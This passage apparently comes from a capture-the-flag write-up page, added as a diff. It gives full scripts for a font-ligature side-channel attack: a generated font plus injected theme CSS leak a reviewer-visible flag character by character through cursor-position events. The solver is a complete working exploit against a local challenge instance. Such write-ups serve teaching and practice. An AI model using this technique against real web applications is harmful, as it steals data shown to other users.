+def <span class="tok-f">glyph_name_for_char</span>(c: str) -&gt; str:
+    <span class="tok-k">return</span> <span class="tok-s">"g_"</span> + f<span class="tok-s">"u{ord(c):04x}"</span>
+
+
+def <span class="tok-f">build</span>(prefix: str, out_path: str):
+    all_chars = <span class="tok-f">sorted</span>(<span class="tok-f">set</span>(prefix) | <span class="tok-f">set</span>(CANDS))
+
+    glyph_names = [<span class="tok-s">".notdef"</span>]
+    glyph_names += [<span class="tok-f">glyph_name_for_char</span>(c) for c in all_chars]
+    lig_names = [f<span class="tok-s">"lig_{i}"</span> for i in <span class="tok-f">range</span>(<span class="tok-f">len</span>(CANDS))]
+    glyph_names += lig_names
+
+    fb = <span class="tok-f">FontBuilder</span>(UNITS_PER_EM, isTTF=True)
+    fb.<span class="tok-f">setupGlyphOrder</span>(glyph_names)
+    fb.<span class="tok-f">setupCharacterMap</span>({<span class="tok-f">ord</span>(c): <span class="tok-f">glyph_name_for_char</span>(c) for c in all_chars})
+
+    pen = <span class="tok-f">TTGlyphPen</span>(None)
+    empty_glyph = pen.<span class="tok-f">glyph</span>()
+    fb.<span class="tok-f">setupGlyf</span>({name: empty_glyph for name in glyph_names})
+
+    metrics = {<span class="tok-s">".notdef"</span>: (<span class="tok-n">0</span>, <span class="tok-n">0</span>)}
+    for c in all_chars:
+        metrics[<span class="tok-f">glyph_name_for_char</span>(c)] = (<span class="tok-n">0</span>, <span class="tok-n">0</span>)       # every normal letter = <span class="tok-n">0</span> width
+    for i in <span class="tok-f">range</span>(<span class="tok-f">len</span>(CANDS)):
+        metrics[f<span class="tok-s">"lig_{i}"</span>] = (<span class="tok-f">px</span>(<span class="tok-n">20</span> + <span class="tok-n">12</span> * i), <span class="tok-n">0</span>)      # each candidate = its own width
+
+    fb.<span class="tok-f">setupHorizontalMetrics</span>(metrics)
+    fb.<span class="tok-f">setupHorizontalHeader</span>(ascent=<span class="tok-n">800</span>, descent=-<span class="tok-n">200</span>)
+    fb.<span class="tok-f">setupNameTable</span>({<span class="tok-s">"familyName"</span>: <span class="tok-s">"LeakFont"</span>, <span class="tok-s">"styleName"</span>: <span class="tok-s">"Regular"</span>})
+    fb.<span class="tok-f">setupOS2</span>()
+    fb.<span class="tok-f">setupPost</span>()
+
+    # GSUB: prefix + candidate[i]  -&gt;  lig_i   (for all <span class="tok-n">38</span> candidates)
+    prefix_glyphs = [<span class="tok-f">glyph_name_for_char</span>(c) for c in prefix]
+    rules = []
+    for i, c in <span class="tok-f">enumerate</span>(CANDS):
+        seq = prefix_glyphs + [<span class="tok-f">glyph_name_for_char</span>(c)]
+        rules.<span class="tok-f">append</span>(f<span class="tok-s">"  sub {' '.join(seq)} by lig_{i};"</span>)
+
+    fea = <span class="tok-s">"languagesystem DFLT dflt;\nfeature liga {\n"</span> + <span class="tok-s">"\n"</span>.<span class="tok-f">join</span>(rules) + <span class="tok-s">"\n} liga;\n"</span>
+    <span class="tok-f">addOpenTypeFeaturesFromString</span>(fb.font, fea)
+
+    fb.<span class="tok-f">save</span>(out_path)
+
+
+<span class="tok-k">if</span> __name__ == <span class="tok-s">"__main__"</span>:
+    <span class="tok-k">if</span> <span class="tok-f">len</span>(sys.argv) != <span class="tok-n">3</span>:
+        <span class="tok-f">print</span>(<span class="tok-s">"usage: python3 make_leak_font.py &lt;known_prefix&gt; &lt;output.ttf&gt;"</span>)
+        sys.<span class="tok-f">exit</span>(<span class="tok-n">1</span>)
+    <span class="tok-f">build</span>(sys.argv[<span class="tok-n">1</span>], sys.argv[<span class="tok-n">2</span>])</pre>
+<p class="label">solve.py</p>
+<pre class="code"><span class="tok-s">""</span>"
+Automates the whole leak loop against the running challenge instance.
+Fill in COOKIES with your own session cookie value before running.
+
+Usage:
+    python3 solve.py
+<span class="tok-s">""</span>"
+<span class="tok-k">import</span> re
+<span class="tok-k">import</span> time
+<span class="tok-k">import</span> csv
+<span class="tok-k">import</span> io
+<span class="tok-k">import</span> requests
+
+<span class="tok-k">from</span> make_leak_font <span class="tok-k">import</span> build, CANDS
+
+BASE_URL = <span class="tok-s">"http://127.0.0.1:8000"</span>
+VIDEO_ID = <span class="tok-n">2</span>                       # a video you own
+COOKIES = {
+    <span class="tok-s">"atlas_session"</span>: <span class="tok-s">"PASTE_YOUR_SESSION_COOKIE_VALUE_HERE"</span>,
+}
+
+session = requests.<span class="tok-f">Session</span>()
+session.cookies.<span class="tok-f">update</span>(COOKIES)
+
+FLAG_PREFIX = <span class="tok-s">"shellmates{"</span>
+FONT_PATH = <span class="tok-s">"/tmp/round.ttf"</span>
+
+ROW_RE = re.<span class="tok-f">compile</span>(
+    r<span class="tok-s">'&lt;div class="review-row"&gt;&lt;span class="review-status (\\w+)"&gt;&lt;/span&gt;'</span>
+    r<span class="tok-s">'&lt;div&gt;&lt;strong&gt;\\w+&lt;/strong&gt;&lt;small title="([^"]+)"&gt;'</span>
+)
+
+
+def <span class="tok-f">get_current_reviews</span>():
+    page = session.<span class="tok-f">get</span>(f<span class="tok-s">"{BASE_URL}/studio/videos/{VIDEO_ID}"</span>).text
+    <span class="tok-k">return</span> ROW_RE.<span class="tok-f">findall</span>(page)
+
+
+def <span class="tok-f">upload_font</span>(path, filename=<span class="tok-s">"leak.ttf"</span>):
+    with <span class="tok-f">open</span>(path, <span class="tok-s">"rb"</span>) as f:
+        r = session.<span class="tok-f">post</span>(
+            f<span class="tok-s">"{BASE_URL}/studio/videos/{VIDEO_ID}/assets"</span>,
+            files={<span class="tok-s">"files"</span>: (filename, f, <span class="tok-s">"font/ttf"</span>)},
+        )
+    r.<span class="tok-f">raise_for_status</span>()
+    <span class="tok-k">return</span> filename
+
+
+def <span class="tok-f">set_theme</span>(font_filename):
+    css = f<span class="tok-s">""</span>"
+@font-face {{
+  font-family: <span class="tok-s">"LeakFont"</span>;
+  src: <span class="tok-f">url</span>(/assets/{VIDEO_ID}/{font_filename});
+}}
+.review-audit {{ padding-left: 260px !important; }}
+.audit-inner {{ padding-right: <span class="tok-n">0</span> !important; }}
+.audit-label, .audit-note {{ display: none !important; }}
+.audit-mark {{
+  font-family: <span class="tok-s">"LeakFont"</span> !important;
+  font-size: 16px !important;
+  white-space: nowrap !important;
+}}
+<span class="tok-s">""</span>".<span class="tok-f">strip</span>()
+    r = session.<span class="tok-f">post</span>(f<span class="tok-s">"{BASE_URL}/studio/videos/{VIDEO_ID}/theme"</span>, data={<span class="tok-s">"theme"</span>: css})
+    r.<span class="tok-f">raise_for_status</span>()
+
+
+def <span class="tok-f">submit_for_review</span>():
+    r = session.<span class="tok-f">post</span>(f<span class="tok-s">"{BASE_URL}/studio/videos/{VIDEO_ID}/submit"</span>, data={})
+    r.<span class="tok-f">raise_for_status</span>()
+
+
+def <span class="tok-f">wait_until_clear</span>(poll_seconds=<span class="tok-n">2</span>, timeout=<span class="tok-n">90</span>):
+    deadline = time.<span class="tok-f">time</span>() + timeout
+    while time.<span class="tok-f">time</span>() &lt; deadline:
+        <span class="tok-k">if</span> not <span class="tok-f">any</span>(status == <span class="tok-s">"queued"</span> for status, _ in <span class="tok-f">get_current_reviews</span>()):
+            <span class="tok-k">return</span>
+        time.<span class="tok-f">sleep</span>(poll_seconds)
+    raise <span class="tok-f">TimeoutError</span>(<span class="tok-s">"Previous job never cleared before timeout."</span>)
+
+
+def <span class="tok-f">wait_for_job_and_get_id</span>(before_ids, poll_seconds=<span class="tok-n">2</span>, timeout=<span class="tok-n">90</span>):
+    deadline = time.<span class="tok-f">time</span>() + timeout
+    new_job_id = None
+
+    while time.<span class="tok-f">time</span>() &lt; deadline:
+        for status, job_id in <span class="tok-f">get_current_reviews</span>():
+            <span class="tok-k">if</span> job_id not in before_ids:
+                new_job_id = job_id
+                break
+        <span class="tok-k">if</span> new_job_id:
+            break
+        time.<span class="tok-f">sleep</span>(poll_seconds)
+    <span class="tok-k">else</span>:
+        raise <span class="tok-f">TimeoutError</span>(<span class="tok-s">"New review job never appeared."</span>)
+
+    while time.<span class="tok-f">time</span>() &lt; deadline:
+        for status, job_id in <span class="tok-f">get_current_reviews</span>():
+            <span class="tok-k">if</span> job_id == new_job_id and status == <span class="tok-s">"done"</span>:
+                <span class="tok-k">return</span> new_job_id
+        time.<span class="tok-f">sleep</span>(poll_seconds)
+    raise <span class="tok-f">TimeoutError</span>(f<span class="tok-s">"Job {new_job_id} never reached 'done'."</span>)
+
+
+def <span class="tok-f">fetch_cursor_x</span>(job_id):
+    r = session.<span class="tok-f">get</span>(
+        f<span class="tok-s">"{BASE_URL}/api/studio/videos/{VIDEO_ID}/events.csv"</span>,
+        params={<span class="tok-s">"job"</span>: job_id},
+    )
+    r.<span class="tok-f">raise_for_status</span>()
+    reader = csv.<span class="tok-f">DictReader</span>(io.<span class="tok-f">StringIO</span>(r.text))
+    move_rows = [row for row in reader
+                 <span class="tok-k">if</span> row.<span class="tok-f">get</span>(<span class="tok-s">"event"</span>) == <span class="tok-s">"move"</span> and row.<span class="tok-f">get</span>(<span class="tok-s">"review"</span>) == job_id]
+    <span class="tok-k">if</span> not move_rows:
+        raise <span class="tok-f">RuntimeError</span>(f<span class="tok-s">"No move rows found for job {job_id}"</span>)
+    <span class="tok-k">return</span> <span class="tok-f">int</span>(move_rows[<span class="tok-n">0</span>][<span class="tok-s">"cursor_x"</span>])
+
+
+def <span class="tok-f">decode_round</span>(prefix):
+    <span class="tok-f">build</span>(prefix, FONT_PATH)
+    fname = <span class="tok-f">upload_font</span>(FONT_PATH)
+    <span class="tok-f">set_theme</span>(fname)
+
+    <span class="tok-f">wait_until_clear</span>()
+    before_ids = {job_id for _, job_id in <span class="tok-f">get_current_reviews</span>()}
+
+    <span class="tok-f">submit_for_review</span>()
+    job_id = <span class="tok-f">wait_for_job_and_get_id</span>(before_ids)
+
+    cursor_x = <span class="tok-f">fetch_cursor_x</span>(job_id)
+    i = <span class="tok-f">round</span>((<span class="tok-n">544</span> - cursor_x) / <span class="tok-n">12</span>)
+    <span class="tok-k">if</span> not (<span class="tok-n">0</span> &lt;= i &lt; <span class="tok-f">len</span>(CANDS)):
+        raise <span class="tok-f">RuntimeError</span>(f<span class="tok-s">"cursor_x={cursor_x} -&gt; i={i} out of range"</span>)
+    <span class="tok-k">return</span> CANDS[i]
+
+
+def <span class="tok-f">main</span>():
+    prefix = FLAG_PREFIX
+    <span class="tok-f">print</span>(<span class="tok-s">"starting from:"</span>, prefix)
+    while True:
+        c = <span class="tok-f">decode_round</span>(prefix)
+        prefix += c
+        <span class="tok-f">print</span>(<span class="tok-s">"decoded so far:"</span>, prefix)
+        <span class="tok-k">if</span> c == <span class="tok-s">"}"</span>:
+            break
+    <span class="tok-f">print</span>(<span class="tok-s">"FLAG:"</span>, prefix)
+
+
+<span class="tok-k">if</span> __name__ == <span class="tok-s">"__main__"</span>:
+    <span class="tok-f">main</span>()</pre>
+<p>Run it with:</p>
+<pre class="code"><span class="tok-k">pip</span> <span class="tok-f">install</span> fonttools requests
+<span class="tok-k">python3</span> solve.py</pre>
+<p>It prints the flag one letter at a time as it’s decoded, and the full flag at the end.</p>
+</div>
+</div>
+<div class="panel" data-panel="source" hidden>
+<p class="src-info">35 files from the challenge source. Files marked <b class="dot"></b> are mentioned in the analysis.</p>
+<div class="explorer" data-source="cursor-parallax"></div>
+</div>
+
+    </div>
+  </div>
+</div>
+<script src="../../assets/lights.js"></script>
+<script src="../source/cursor-parallax.js"></script>
+<script src="../../assets/code-tools.js"></script>
+<script src="../../assets/source.js"></script>
+</body>
+</html>
